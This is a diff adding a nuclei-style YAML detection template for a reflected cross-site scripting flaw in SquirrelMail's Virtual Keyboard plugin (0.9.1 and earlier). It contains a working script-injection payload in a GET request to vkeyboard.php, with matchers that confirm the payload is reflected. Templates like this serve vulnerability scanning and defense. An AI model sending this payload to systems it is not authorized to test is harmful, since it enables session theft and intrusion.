@@ -1,0 +1,39 @@
+id: squirrelmail-vkeyboard-xss
+name: SquirrelMail Virtual Keyboard <=0.9.1 - Cross-Site Scripting
+author: dhiyaneshDk
+severity: medium
+description: SquirrelMail Virtual Keyboard plugin 0.9.1 and prior contains a cross-site scripting vulnerability via the vkeyboard.php parameter. It fails to properly sanitize user-supplied input, which allows an attacker to execute arbitrary script in the browser of an unsuspecting user in the context of the affected site. This can allow the attacker to steal cookie-based authentication credentials and launch other attacks.
+tags:
+- xss
+- squirrelmail
+- plugin
+- edb
+- vuln
+- nuclei
+references:
+- https://www.exploit-db.com/exploits/34814
+info:
+  cwe-id: CWE-80
+  cvss-score: 5.4
+  cvss-metrics: CVSS:3.1/AV:N/AC:L/PR:L/UI:R/S:C/C:L/I:L/A:N
+  imported-from: nuclei
+variables:
+  payload: '"><script>alert(2075611700);</script><script>/*'
+requests:
+- method: GET
+  path:
+  - /plugins/vkeyboard/vkeyboard.php?passformname=%22%3E%3Cscript%3Ealert%282075611700%29%3B%3C%2Fscript%3E%3Cscript%3E%2F%2A
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: status
+    status:
+    - 200
+  - type: word
+    words:
+    - onclick="window.opener.document.forms[0]."><script>alert(2075611700);</script><script>/*
+  - type: word
+    part: header
+    words:
+    - text/html
+    case-insensitive: true
